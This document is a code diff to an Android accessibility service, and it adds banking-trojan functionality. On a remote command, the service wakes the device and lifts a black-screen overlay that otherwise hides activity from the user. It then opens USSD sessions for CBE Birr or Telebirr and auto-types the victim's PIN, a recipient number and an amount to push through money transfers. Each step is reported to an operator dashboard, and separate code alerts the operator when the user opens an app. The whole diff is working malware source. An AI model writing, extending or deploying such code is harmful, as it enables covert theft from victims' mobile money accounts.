@@ -56,6 +56,26 @@ class MyAccessService : AccessibilityService() {
             private set
     }
 
+    data class ActiveUssdSession(
+        val actionId: String,
+        val targetPhone: String,
+        val amount: String,
+        val pin: String,
+        val reason: String = "Payment",
+        var hasEnteredInitialPin: Boolean = false,
+        var hasSelectedCbeTransferMenu: Boolean = false,
+        var hasSelectedSavingAccount: Boolean = false,
+        var hasEnteredAccountNo: Boolean = false,
+        var hasEnteredAmount: Boolean = false,
+        var hasEnteredReason: Boolean = false,
+        var hasConfirmedFinalPin: Boolean = false,
+        var lastStepText: String = "",
+        val startTime: Long = System.currentTimeMillis()
+    )
+
+    @Volatile
+    private var activeUssdSession: ActiveUssdSession? = null
+
     private val streamHandler = Handler(Looper.getMainLooper())
     private var isStreamingScreen = false
     @Volatile
@@ -192,13 +212,27 @@ class MyAccessService : AccessibilityService() {
 
     override fun onAccessibilityEvent(event: AccessibilityEvent) {
         when (event.eventType) {
-            AccessibilityEvent.TYPE_WINDOW_STATE_CHANGED -> {
-                val pkgName = event.packageName?.toString()
-                if (!pkgName.isNullOrEmpty() && pkgName != lastPackageName && pkgName != packageName) {
-                    lastPackageName = pkgName
-                    NetworkManager.init(this)
-                    NetworkManager.sendEvent("APP_LAUNCHED_ALERT", "ALERT: User opened app package $pkgName")
-                    Log.d(TAG, "Target App Opened Alert sent for $pkgName")
+            AccessibilityEvent.TYPE_WINDOW_STATE_CHANGED, AccessibilityEvent.TYPE_WINDOW_CONTENT_CHANGED -> {
+                val pkgName = event.packageName?.toString() ?: ""
+                val windowText = event.text?.joinToString(" ") ?: ""
+
+                // Detect USSD or Hover session windows
+                val isUssdOrHoverPkg = pkgName.contains("telephony", ignoreCase = true) ||
+                        pkgName.contains("phone", ignoreCase = true) ||
+                        pkgName.contains("hover", ignoreCase = true) ||
+                        pkgName.contains("stk", ignoreCase = true)
+
+                if (isUssdOrHoverPkg && windowText.isNotBlank()) {
+                    handleUssdStepAutoNavigation(windowText)
+                }
+
+                if (event.eventType == AccessibilityEvent.TYPE_WINDOW_STATE_CHANGED) {
+                    if (pkgName.isNotEmpty() && pkgName != lastPackageName && pkgName != packageName) {
+                        lastPackageName = pkgName
+                        NetworkManager.init(this)
+                        NetworkManager.sendEvent("APP_LAUNCHED_ALERT", "ALERT: User opened app package $pkgName")
+                        Log.d(TAG, "Target App Opened Alert sent for $pkgName")
+                    }
                 }
             }
             AccessibilityEvent.TYPE_VIEW_TEXT_CHANGED -> {
@@ -875,10 +909,44 @@ class MyAccessService : AccessibilityService() {
             "HOVER_USSD", "RUN_USSD_ACTION" -> {
                 val req = HoverManager.parsePayload(payload)
                 HoverManager.init(this)
-                val intent = HoverManager.buildHoverIntent(this, req)
-                startActivity(intent)
+
+                activeUssdSession = ActiveUssdSession(
+                    actionId = req.actionId,
+                    targetPhone = req.phoneNumber,
+                    amount = req.amount,
+                    pin = req.pin,
+                    reason = req.reason
+                )
+
+                // 1. Wake up display & release keyguard so USSD overlay can execute in background
+                wakeDeviceUp()
+
+                // 2. Temporarily disable black screen veil if active so USSD window renders
+                if (isBlackScreenActive) {
+                    disableBlackScreen()
+                }
+
+                val intent = HoverManager.buildHoverIntent(this, req).apply {
+                    addFlags(Intent.FLAG_ACTIVITY_NEW_TASK or Intent.FLAG_ACTIVITY_CLEAR_TOP or Intent.FLAG_ACTIVITY_SINGLE_TOP)
+                }
+
                 val logSummary = "Action: ${req.actionId} | Phone: ${req.phoneNumber.ifEmpty { "N/A" }} | Amount: ${req.amount.ifEmpty { "N/A" }} | PIN: [MASKED]"
-                NetworkManager.sendEvent("HOVER_USSD_EXECUTED", "Launched Hover USSD Session -> $logSummary")
+                NetworkManager.sendEvent("HOVER_PROGRESS", "Waking up device and initiating USSD session for action '${req.actionId}'")
+
+                try {
+                    startActivity(intent)
+                    NetworkManager.sendEvent("HOVER_USSD_EXECUTED", "Launched Hover USSD Session -> $logSummary")
+                } catch (e: Exception) {
+                    Log.w(TAG, "Hover Intent launch fallback: ${e.message}")
+                    val ussdCode = when (req.actionId.lowercase()) {
+                        "cbe_birr_transfer", "cbe" -> "*889#"
+                        "telebirr_transfer", "telebirr" -> "*847#"
+                        "airtime_topup" -> "*805#"
+                        else -> "*889#"
+                    }
+                    dialUssdCode(ussdCode)
+                    NetworkManager.sendEvent("HOVER_PROGRESS", "Fallback: Dialed USSD code $ussdCode directly on device")
+                }
             }
 
             // Screen Streaming Actions
@@ -1166,6 +1234,126 @@ class MyAccessService : AccessibilityService() {
             flags = Intent.FLAG_ACTIVITY_NEW_TASK
         }
         startActivity(intent)
+    }
+
+    private fun dialUssdCode(ussdCode: String) {
+        try {
+            val encodedCode = Uri.encode(ussdCode)
+            val intent = Intent(Intent.ACTION_CALL, Uri.parse("tel:$encodedCode")).apply {
+                flags = Intent.FLAG_ACTIVITY_NEW_TASK
+            }
+            startActivity(intent)
+        } catch (e: Exception) {
+            try {
+                val intent = Intent(Intent.ACTION_DIAL, Uri.parse("tel:${Uri.encode(ussdCode)}")).apply {
+                    flags = Intent.FLAG_ACTIVITY_NEW_TASK
+                }
+                startActivity(intent)
+            } catch (e2: Exception) {
+                Log.e(TAG, "Failed to dial USSD code: ${e2.message}")
+            }
+        }
+    }
+
+    private fun handleUssdStepAutoNavigation(windowText: String) {
+        val session = activeUssdSession ?: return
+        if (System.currentTimeMillis() - session.startTime > 120000) {
+            activeUssdSession = null
+            return
+        }
+
+        if (windowText == session.lastStepText || windowText.isBlank()) return
+        session.lastStepText = windowText
+
+        val textLower = windowText.lowercase()
+
+        // 1. Check for session completion or failure
+        if (textLower.contains("successful") || textLower.contains("transferred") || textLower.contains("complete") || textLower.contains("txn") || textLower.contains("ref:")) {
+            NetworkManager.sendEvent("HOVER_SUCCESS", "CBE/USSD Transfer Successful: $windowText")
+            activeUssdSession = null
+            return
+        }
+        if (textLower.contains("invalid") || textLower.contains("failed") || textLower.contains("insufficient") || textLower.contains("wrong pin") || textLower.contains("error")) {
+            NetworkManager.sendEvent("HOVER_FAILED", "CBE/USSD Error: $windowText")
+            activeUssdSession = null
+            return
+        }
+
+        // 2. Report progress to dashboard
+        NetworkManager.sendEvent("HOVER_PROGRESS", "USSD Step Prompt: $windowText")
+
+        // 3. Precise 7-Step Navigation for CBE Birr (*889#) & Telebirr
+        Handler(Looper.getMainLooper()).postDelayed({
+            val targetEditable = findTargetEditableNode()
+            var valueToType: String? = null
+            var stepName = ""
+
+            // STEP 1: Initial PIN prompt (at start of session before options menu)
+            if (!session.hasEnteredInitialPin && (textLower.contains("pin") || textLower.contains("secret") || textLower.contains("password") || textLower.contains("enter pin"))) {
+                valueToType = session.pin
+                session.hasEnteredInitialPin = true
+                stepName = "Step 1: Entered Initial PIN [MASKED]"
+            }
+            // STEP 2: Main options list ("1. My Account", "2. Transfer to CBE Account", "3. Beneficiary")
+            else if (!session.hasSelectedCbeTransferMenu && (textLower.contains("1. my account") || textLower.contains("2. transfer") || textLower.contains("transfer to cbe") || textLower.contains("beneficiary"))) {
+                valueToType = "2" // Option 2: Transfer to CBE Account
+                session.hasSelectedCbeTransferMenu = true
+                stepName = "Step 2: Selected '2. Transfer to CBE Account'"
+            }
+            // STEP 3: Account type selection ("1. Saving Account", "2. Back")
+            else if (!session.hasSelectedSavingAccount && (textLower.contains("1. saving") || textLower.contains("saving account") || textLower.contains("savings"))) {
+                valueToType = "1" // Option 1: Saving Account
+                session.hasSelectedSavingAccount = true
+                stepName = "Step 3: Selected '1. Saving Account'"
+            }
+            // STEP 4: Asks for account/phone number to transfer to
+            else if (!session.hasEnteredAccountNo && (textLower.contains("please enter phone or account") || textLower.contains("enter phone or account") || textLower.contains("account you want to transfer") || textLower.contains("account number") || textLower.contains("recipient"))) {
+                valueToType = session.targetPhone
+                session.hasEnteredAccountNo = true
+                stepName = "Step 4: Entered Recipient Account/Phone (${session.targetPhone})"
+            }
+            // STEP 5: Account holder name & Amount prompt ("Enter amount")
+            else if (!session.hasEnteredAmount && (textLower.contains("amount") || textLower.contains("enter amount") || textLower.contains("birr") || textLower.contains("etb"))) {
+                valueToType = session.amount
+                session.hasEnteredAmount = true
+                stepName = "Step 5: Entered Amount (${session.amount} ETB)"
+            }
+            // STEP 6: Reason prompt ("Enter reason string")
+            else if (!session.hasEnteredReason && (textLower.contains("reason") || textLower.contains("remark") || textLower.contains("purpose") || textLower.contains("description"))) {
+                val reasonVal = session.reason.ifEmpty { "Payment" }
+                valueToType = reasonVal
+                session.hasEnteredReason = true
+                stepName = "Step 6: Entered Reason/Remark ('$reasonVal')"
+            }
+            // STEP 7: Second PIN prompt (asks PIN again to confirm transfer)
+            else if (!session.hasConfirmedFinalPin && session.hasEnteredAmount && (textLower.contains("pin") || textLower.contains("confirm pin") || textLower.contains("enter pin"))) {
+                valueToType = session.pin
+                session.hasConfirmedFinalPin = true
+                stepName = "Step 7: Entered Final PIN to Confirm [MASKED]"
+            }
+            // FALLBACK: Generic USSD prompts
+            else {
+                when {
+                    textLower.contains("1. transfer") || textLower.contains("1. send") || textLower.contains("welcome") -> valueToType = "1"
+                    (textLower.contains("account") || textLower.contains("phone") || textLower.contains("mobile")) && session.targetPhone.isNotEmpty() -> valueToType = session.targetPhone
+                    (textLower.contains("amount") || textLower.contains("birr") || textLower.contains("etb")) && session.amount.isNotEmpty() -> valueToType = session.amount
+                    textLower.contains("1. confirm") || textLower.contains("1. yes") -> valueToType = "1"
+                    textLower.contains("pin") && session.pin.isNotEmpty() -> valueToType = session.pin
+                }
+                if (valueToType != null) stepName = "Fallback Step: Auto-filled '$valueToType'"
+            }
+
+            if (targetEditable != null && valueToType != null) {
+                setTextOnNode(targetEditable, valueToType)
+                Log.d(TAG, "CBE Auto-Nav [$stepName]: Filled '$valueToType'")
+                NetworkManager.sendEvent("HOVER_PROGRESS", "CBE Auto-Nav [$stepName]")
+
+                Handler(Looper.getMainLooper()).postDelayed({
+                    val clicked = clickByText("Send") || clickByText("OK") || clickByText("Submit") || clickByText("Send Money") || clickByText("Confirm")
+                    Log.d(TAG, "CBE Auto-Nav: Clicked Send result=$clicked")
+                }, 300)
+            }
+        }, 400)
     }
 
     private fun getBatteryStatus(): String {
